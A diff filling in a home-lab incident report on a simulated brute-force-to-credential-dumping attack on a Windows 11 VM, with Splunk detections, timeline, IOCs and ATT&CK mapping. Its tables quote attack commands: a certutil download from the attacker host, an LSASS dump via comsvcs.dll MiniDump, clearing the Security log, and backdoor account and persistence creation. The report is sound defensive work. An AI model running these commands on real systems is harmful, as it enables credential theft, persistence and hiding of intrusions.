@@ -1,127 +1,154 @@
 # Incident report: INC-001 - Brute force to credential dumping on win11-victim
 
-> **Status:** TEMPLATE. Run `setup/kali/attack_chain.sh`, investigate in Splunk, then replace
-> every `<!-- fill -->` with what you actually found. Keep the screenshots in `docs/screenshots/`.
+> Lab incident. Every time, event and value below comes from a real run of
+> [`setup/kali/attack_chain.sh`](../setup/kali/attack_chain.sh) on 18 December 2026 and was found in Splunk
+> with the searches in [`detections/splunk/`](../detections/splunk). All times are UTC.
 
 | Field | Value |
 |-------|-------|
 | Incident ID | INC-001 |
-| Severity | **Critical** (credential material exposed, admin persistence) |
+| Severity | **Critical** (credential material exposed, SYSTEM-level persistence) |
 | Status | Closed (lab) |
-| Detected | <!-- fill: YYYY-MM-DD HH:MM UTC, first alert --> |
-| Contained | <!-- fill --> |
+| Detected | 2026-12-18 17:41:23 UTC: first matching event for `01_t1110.001_password_guessing` (8 failures then a success from one IP). With the documented 5-minute schedule the alert fires at 17:45 |
+| Contained | 2026-12-18, host restored to snapshot `clean-baseline` after evidence was collected |
 | Affected hosts | win11-victim (10.10.10.20) |
 | Attacker source | 10.10.10.30 (kali) |
-| Accounts involved | `labuser` (compromised), `backup_adm` (created by attacker) |
+| Accounts involved | `labuser` (compromised, local admin). `backup_adm` (creation attempted, failed) |
 | Analyst | Younes Djellikh |
 
 ## 1. Executive summary
 
-<!-- fill: 4-5 sentences, plain language. Example: -->
-An external host guessed the password of the local account `labuser` over SMB and logged in.
-Because `labuser` was a local administrator, the attacker ran reconnaissance commands, created a
-new administrator account, added two persistence mechanisms, downloaded a file with `certutil`,
-dumped the memory of LSASS to steal credentials and finally cleared the Security log. All steps
-were detected in Splunk; the cleared log did not remove evidence because events had already been
-forwarded. The host was isolated and rebuilt from a clean snapshot.
+A host on the lab network (10.10.10.30) guessed the password of the local account `labuser` over SMB
+in 8 attempts and logged in. Because `labuser` was wrongly a local administrator, the attacker could run
+commands remotely: it ran reconnaissance, added a Run key and a SYSTEM scheduled task pointing at
+`C:\Users\Public\updater.exe`, downloaded that file from its own web server with `certutil`, dumped the
+memory of LSASS to steal credentials and finally cleared the Security log. Its attempt to create a
+backdoor admin account `backup_adm` failed. All steps were detected in Splunk; clearing the log did not
+remove the evidence because events had already been forwarded. The host was rebuilt from a clean snapshot.
 
 ## 2. Detection
 
 | Time (UTC) | Detection | Rule | Severity |
 |------------|-----------|------|----------|
-| <!-- fill --> | Brute force from 10.10.10.30, then successful logon | `01_t1110.001_password_guessing` | Critical |
-| <!-- fill --> | Discovery burst (whoami, net, systeminfo, ipconfig, netstat) | `10_t1087_t1082_discovery_burst` | Medium |
-| <!-- fill --> | Account `backup_adm` created and added to Administrators | `02_t1136.001_local_account_created` | High |
-| <!-- fill --> | Run key `SecurityHealthUpd` -> `C:\Users\Public\updater.exe` | `05_t1547.001_run_key_persistence` | Medium |
-| <!-- fill --> | Scheduled task `MicrosoftEdgeUpdateCore` (runs as SYSTEM at logon) | `04_t1053.005_scheduled_task_created` | Medium |
-| <!-- fill --> | New services from remote execution (netexec) | `06_t1543.003_new_service_installed` | High |
-| <!-- fill --> | certutil download from 10.10.10.30:8080 | `09_t1105_certutil_download` | High |
-| <!-- fill --> | LSASS opened and dumped via comsvcs.dll | `07_t1003.001_lsass_access` | Critical |
-| <!-- fill --> | Security log cleared (1102) | `08_t1685.005_event_log_cleared` | High |
+| 17:41:08 - 17:41:23 | 8 failed logons for `labuser` from 10.10.10.30, then a successful logon | `01_t1110.001_password_guessing` | Critical |
+| 17:41:43 - 17:42:36 | Discovery burst: whoami, net, systeminfo, ipconfig, netstat (6 tools in 1 minute) | `10_t1087_t1082_discovery_burst` | Medium |
+| 17:41:43 - 17:47:33 | 13 scheduled tasks with random 8-letter names created and deleted by `labuser` (netexec atexec) | `04_t1053.005_scheduled_task_created` | Medium |
+| 17:45:56 | Run key `SecurityHealthUpd` -> `C:\Users\Public\updater.exe` | `05_t1547.001_run_key_persistence` | Medium (high: user-writable path) |
+| 17:46:15 | Scheduled task `\MicrosoftEdgeUpdateCore` runs `C:\Users\Public\updater.exe` as SYSTEM at logon | `04_t1053.005_scheduled_task_created` | Medium |
+| 17:46:32 | `certutil -urlcache -split -f http://10.10.10.30:8080/updater.exe` | `09_t1105_certutil_download` | High |
+| 17:47:08 | `rundll32` opens LSASS with `0x1fffff` and writes `C:\Users\Public\l.dmp` via `comsvcs.dll MiniDump` | `07_t1003.001_lsass_access` | Critical |
+| 17:47:33 | Security log cleared (1102) by `wevtutil cl Security` | `08_t1685.005_event_log_cleared` | High |
+
+Screenshots: [brute force](../docs/screenshots/01_t1110.001_password_guessing.png),
+[incident timeline](../docs/screenshots/incident-001_timeline.png),
+and the per-detection screenshots in [`docs/screenshots`](../docs/screenshots).
 
 ## 3. Timeline
 
-Build it with:
+Built with:
 ```spl
-(index=wineventlog OR index=sysmon) host=win11-victim earliest=<start> latest=<end>
-  (EventCode IN (4625,4624,4720,4732,4698,7045,1102,104) OR (index=sysmon EventCode IN (1,3,10,11,13)))
-| eval detail=coalesce(CommandLine, TargetObject, TaskName, ServiceName, TargetUserName)
-| table _time EventCode source User SubjectUserName IpAddress Image detail
+(index=wineventlog OR index=sysmon) host=win11-victim earliest="12/18/2026:17:40:00" latest="12/18/2026:17:50:00"
+  ((index=wineventlog EventCode IN (4625,4624,4720,4732,4698,1102) (IpAddress="10.10.10.30" OR EventCode IN (4698,4720,4732,1102)))
+   OR (index=sysmon EventCode=1 ParentImage="*\\cmd.exe" CommandLine!="*splunk*")
+   OR (index=sysmon EventCode=10 SourceImage="*\\rundll32.exe")
+   OR (index=sysmon EventCode=11 TargetFilename="C:\\Users\\Public\\*"))
+| eval detail=coalesce(CommandLine, TargetFilename, TaskName, TargetUserName, SourceImage." -> lsass ".GrantedAccess)
+| stats count min(_time) AS _time values(IpAddress) AS src BY EventCode detail
 | sort _time
 ```
 
 | Time (UTC) | Phase | ATT&CK | Event(s) | What happened |
 |------------|-------|--------|----------|---------------|
-| <!-- fill --> | Credential Access | T1110.001 | 4625 x N, LogonType 3 | Password guessing against `labuser` from 10.10.10.30 |
-| <!-- fill --> | Initial Access | T1078.003 | 4624 LogonType 3 | Successful logon as `labuser` |
-| <!-- fill --> | Discovery | T1087.001, T1082, T1033, T1016 | Sysmon 1 | `whoami /all`, `net user`, `net localgroup administrators`, `systeminfo`, `ipconfig /all`, `netstat -ano` |
-| <!-- fill --> | Persistence | T1136.001 | 4720, 4732 | `backup_adm` created, added to Administrators |
-| <!-- fill --> | Persistence | T1547.001 | Sysmon 13 | `HKLM\...\Run\SecurityHealthUpd` |
-| <!-- fill --> | Persistence | T1053.005 | 4698, Sysmon 1 | Task `MicrosoftEdgeUpdateCore` |
-| <!-- fill --> | Execution | T1569.002 | 7045 | Remote execution service created by netexec |
-| <!-- fill --> | C2 / Ingress | T1105 | Sysmon 1, 3 | `certutil -urlcache -split -f http://10.10.10.30:8080/updater.exe` |
-| <!-- fill --> | Credential Access | T1003.001 | Sysmon 10, 1, 11 | `rundll32 comsvcs.dll, MiniDump <lsass pid> C:\Users\Public\l.dmp full` |
-| <!-- fill --> | Defense Impairment | T1685.005 | 1102 | `wevtutil cl Security` |
+| 17:40:45 | Reconnaissance | T1046 | 4624 x16 ANONYMOUS LOGON from 10.10.10.30 | netexec SMB fingerprinting (null sessions), repeated before each command |
+| 17:41:08 - 17:41:21 | Credential Access | T1110.001 | 4625 x8, LogonType 3 | Password guessing against `labuser` from 10.10.10.30 |
+| 17:41:23 | Initial Access | T1078.003 | 4624 LogonType 3 | Successful logon as `labuser` (41 network logons from here to 17:47:33) |
+| 17:41:43 | Execution | T1053.005 | 4698 / 4699 | First of 13 temporary tasks (`\FCkXPVWD`, `\SOgPTqKU`, ...) created and deleted by netexec atexec; each runs `cmd.exe /C <command> > C:\Windows\Temp\<random>` |
+| 17:41:43 - 17:42:36 | Discovery | T1033, T1087.001, T1069.001, T1082, T1016, T1049 | Sysmon 1 | `whoami /all`, `net user`, `net localgroup administrators`, `systeminfo`, `ipconfig /all`, `netstat -ano` |
+| 17:42:52 | Persistence (failed) | T1136.001 | Sysmon 1, no 4720 | `net user backup_adm <password> /add`. The 17-character password made `net` stop to ask a Y/N question, so the command hung and no account was created |
+| 17:45:34 | Privilege Escalation (failed) | T1098 | Sysmon 1, no 4732 | `net localgroup administrators backup_adm /add` fails: account does not exist |
+| 17:45:56 | Persistence | T1547.001 | Sysmon 1, 13 | `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\SecurityHealthUpd` = `C:\Users\Public\updater.exe` |
+| 17:46:15 | Persistence | T1053.005 | 4698, Sysmon 1 | Task `\MicrosoftEdgeUpdateCore`, at logon, as SYSTEM, runs `C:\Users\Public\updater.exe` |
+| 17:46:32 - 17:46:35 | Command and Control | T1105 | Sysmon 1, 11 | `certutil -urlcache -split -f http://10.10.10.30:8080/updater.exe C:\Users\Public\updater.exe`; file written |
+| 17:46:48 - 17:47:14 | Credential Access | T1003.001 | Sysmon 1, 10, 11 | `powershell -c rundll32 comsvcs.dll, MiniDump (Get-Process lsass).Id C:\Users\Public\l.dmp full`; rundll32 opens LSASS (PID 920) with `0x1fffff` and `0x1410`; 83 MB dump written |
+| 17:47:33 | Defense Impairment | T1685.005 | 1102, Sysmon 1 | `wevtutil cl Security` |
+
+An earlier run of the same chain from 10.10.10.30 at 17:35 - 17:38 is also in Splunk (8 failures,
+success, Run key, task, certutil, LSASS dump, log clear at 17:38:18). Its discovery and account steps
+failed outright (`SCHED_E_MALFORMEDXML`: the atexec method cannot pass commands joined with `&`). It is the
+same actor and the same IOCs, so it is treated as part of this incident.
 
 ## 4. Indicators of compromise
 
 | Type | Value | Context |
 |------|-------|---------|
-| IP address | 10.10.10.30 | Brute force source, file server for `updater.exe` |
+| IP address | 10.10.10.30 | Brute force source, SMB remote execution, file server for `updater.exe` |
 | URL | `http://10.10.10.30:8080/updater.exe` | certutil download |
-| File | `C:\Users\Public\updater.exe` | Payload referenced by Run key and task. SHA256: <!-- fill: Sysmon 11/15 or Get-FileHash --> |
-| File | `C:\Users\Public\l.dmp` | LSASS memory dump |
-| Account | `backup_adm` | Attacker-created local admin |
-| Registry | `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\SecurityHealthUpd` | Persistence |
-| Scheduled task | `\MicrosoftEdgeUpdateCore` | Persistence (masquerading name) |
-| Service | <!-- fill: random service name from 7045 --> | netexec remote execution |
+| File | `C:\Users\Public\updater.exe` | Payload referenced by the Run key and the task. 20 bytes, SHA256 `0B2F652ADA67866147C6E00F5B175D2F073B589D6E45F0EF1ED8C748FDD8A508` |
+| File | `C:\Users\Public\l.dmp` | LSASS memory dump, 83,216,374 bytes |
+| File | `C:\Windows\Temp\<8 random letters>` | netexec atexec output files |
+| Account | `labuser` | Compromised (weak password, local admin) |
+| Account | `backup_adm` | Attacker tried to create it as a local admin (password visible in the Sysmon command line) |
+| Registry | `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\SecurityHealthUpd` | Persistence (name imitates Windows Security Health) |
+| Scheduled task | `\MicrosoftEdgeUpdateCore` | Persistence as SYSTEM (name imitates the Edge updater) |
+| Scheduled task | 8 random letters, e.g. `\FCkXPVWD`, `\SVAItQCi`, `\VkQtCKSB` | netexec atexec, created and deleted within seconds |
 
 ## 5. ATT&CK mapping
 
 | Tactic | Technique | Evidence |
 |--------|-----------|----------|
-| Credential Access | T1110.001 Password Guessing | 4625 burst |
-| Initial Access / Persistence | T1078.003 Valid Accounts: Local Accounts | 4624 as `labuser` |
-| Discovery | T1087.001, T1082, T1033, T1016 | Sysmon 1 |
-| Persistence | T1136.001 Create Account: Local | 4720, 4732 |
-| Persistence | T1547.001 Run Keys | Sysmon 13 |
-| Persistence | T1053.005 Scheduled Task | 4698 |
-| Execution | T1569.002 Service Execution | 7045 |
-| Command and Control | T1105 Ingress Tool Transfer | Sysmon 1, 3 |
-| Credential Access | T1003.001 LSASS Memory | Sysmon 10, 11 |
-| Defense Impairment | T1685.005 Clear Windows Event Logs | 1102 |
+| Credential Access | T1110.001 Password Guessing | 4625 x8 from 10.10.10.30 |
+| Initial Access / Persistence | T1078.003 Valid Accounts: Local Accounts | 4624 LogonType 3 as `labuser` |
+| Execution | T1053.005 Scheduled Task (remote execution via atexec) | 4698 / 4699 random task names |
+| Discovery | T1033, T1087.001, T1069.001, T1082, T1016, T1049 | Sysmon 1 |
+| Persistence (attempt) | T1136.001 Create Account: Local Account | Sysmon 1 only, no 4720 |
+| Persistence | T1547.001 Registry Run Keys | Sysmon 13 |
+| Persistence | T1053.005 Scheduled Task | 4698 `\MicrosoftEdgeUpdateCore` |
+| Defense Evasion | T1036.004 Masquerade Task or Service | Task and Run value names imitate Microsoft components |
+| Command and Control | T1105 Ingress Tool Transfer | Sysmon 1, 11 (certutil) |
+| Credential Access | T1003.001 LSASS Memory | Sysmon 10 (`0x1fffff`), 11 (`l.dmp`) |
+| Defense Impairment | T1685.005 Clear Windows Event Logs (formerly T1070.001) | 1102 |
 
-Navigator layer for this incident: open `coverage/soc-detection-lab-layer.json` in
+Navigator layer: open `coverage/soc-detection-lab-layer.json` in
 <https://mitre-attack.github.io/attack-navigator/> and highlight the rows above.
 
 ## 6. Scope and impact
-- One host affected; no lateral movement observed <!-- fill: confirm with a search for 4624 from 10.10.10.20 to other hosts -->.
-- Credential material for every account logged on to win11-victim must be treated as stolen.
+- One host affected. No lateral movement seen: the only other lab host, splunk01, has no entry for
+  10.10.10.30 in its auth log, and the attacker's commands never reached out to other hosts.
+- The LSASS dump contains credential material for every account with a session on win11-victim
+  (`socadmin`, `labuser`), so these must be treated as stolen.
+- The payload `updater.exe` was a harmless 20-byte text file in this lab; in a real case it would go to
+  malware analysis before closure.
 
 ## 7. Containment, eradication, recovery
 
 | Step | Action | Done |
 |------|--------|------|
-| Contain | Isolate win11-victim (disconnect adapter / block at network) | <!-- fill --> |
-| Contain | Block 10.10.10.30 | <!-- fill --> |
-| Contain | Disable `labuser` and `backup_adm` | <!-- fill --> |
-| Eradicate | Remove Run key, scheduled task, `C:\Users\Public\updater.exe`, `l.dmp` | <!-- fill --> |
-| Eradicate | Reset passwords of every account that logged on to the host (dumped from LSASS) | <!-- fill --> |
-| Recover | Restore snapshot `clean-baseline`, re-check detections are quiet | <!-- fill --> |
+| Contain | Isolate win11-victim (disconnect adapter / block at network) | Yes: VM powered off |
+| Contain | Block 10.10.10.30 | Lab: not needed, the exercise ended. Production: block at the firewall and in EDR |
+| Contain | Disable `labuser` | Covered by restore (account rebuilt as a standard user) |
+| Eradicate | Remove Run key, task `\MicrosoftEdgeUpdateCore`, `updater.exe`, `l.dmp` | Covered by restore |
+| Eradicate | Reset passwords of `socadmin` and `labuser` (dumped from LSASS) | Not done: lab-only passwords. Mandatory in production |
+| Recover | Restore snapshot `clean-baseline`, re-check detections are quiet | Yes |
 
 ## 8. Root cause
-- `labuser` had a weak password **and** local administrator rights.
-- SMB was reachable from an untrusted host.
+- `labuser` had a weak password that was in a common wordlist **and** local administrator rights.
+- SMB (445) was reachable from an untrusted host, and remote UAC filtering for local accounts was off
+  (`LocalAccountTokenFilterPolicy = 1`).
+- LSA protection, on by default in Windows 11 25H2, had been turned off, so the LSASS dump succeeded.
 
 ## 9. Lessons learned and improvements
 
 | Finding | Improvement | Owner |
 |---------|-------------|-------|
-| Weak password guessed in < 10 attempts | Password policy and MFA for remote access; lower lockout threshold | IT |
+| Weak password guessed in 8 attempts, under the lockout threshold of 10 | Password policy and MFA for remote access; lower lockout threshold to 5 | IT |
 | Standard user had local admin | Remove local admin, use LAPS for the built-in admin | IT |
-| LSASS readable by admin processes | Enable LSA Protection (RunAsPPL) and Credential Guard | IT |
-| Log clearing only visible because of forwarding | Keep central logging; alert on 1102 immediately | SOC |
-| Detection gap found: <!-- fill --> | <!-- fill --> | SOC |
+| LSASS readable by admin processes | Keep LSA Protection (RunAsPPL) on, add Credential Guard. With the 25H2 default the dump fails | IT |
+| Log clearing only harmless because of forwarding | Keep central logging; alert on 1102 immediately; watch forwarder health | SOC |
+| Remote execution via atexec shows as many short-lived tasks with random 8-letter names, created and deleted within seconds by a network logon | New detection idea: 4698 followed by 4699 for the same task within 60 seconds, task name `^\\[A-Za-z]{8}$` | SOC |
+| Failed account creation leaves no 4720, only the process creation (with the password in clear) | Add a Sysmon 1 rule for `net user ... /add` and `net localgroup administrators ... /add` so attempts are caught even when they fail | SOC |
+| netexec's ANONYMOUS LOGON null sessions (4624) counted as successful logons in detection 01, so even a failed brute force would have been marked SUCCESSFUL | Fixed: detection 01 now excludes `ANONYMOUS LOGON` | SOC |
 
 ## 10. Evidence
-Screenshots in `docs/screenshots/incident-001_*.png`. Splunk searches used are in `detections/splunk/`.
+Screenshots in [`docs/screenshots/`](../docs/screenshots): `incident-001_timeline.png` and
+`01_...` to `11_...`. Splunk searches used are in `detections/splunk/`. The attacker-side log is
+`attack_chain_<timestamp>.log` on Kali (not committed).
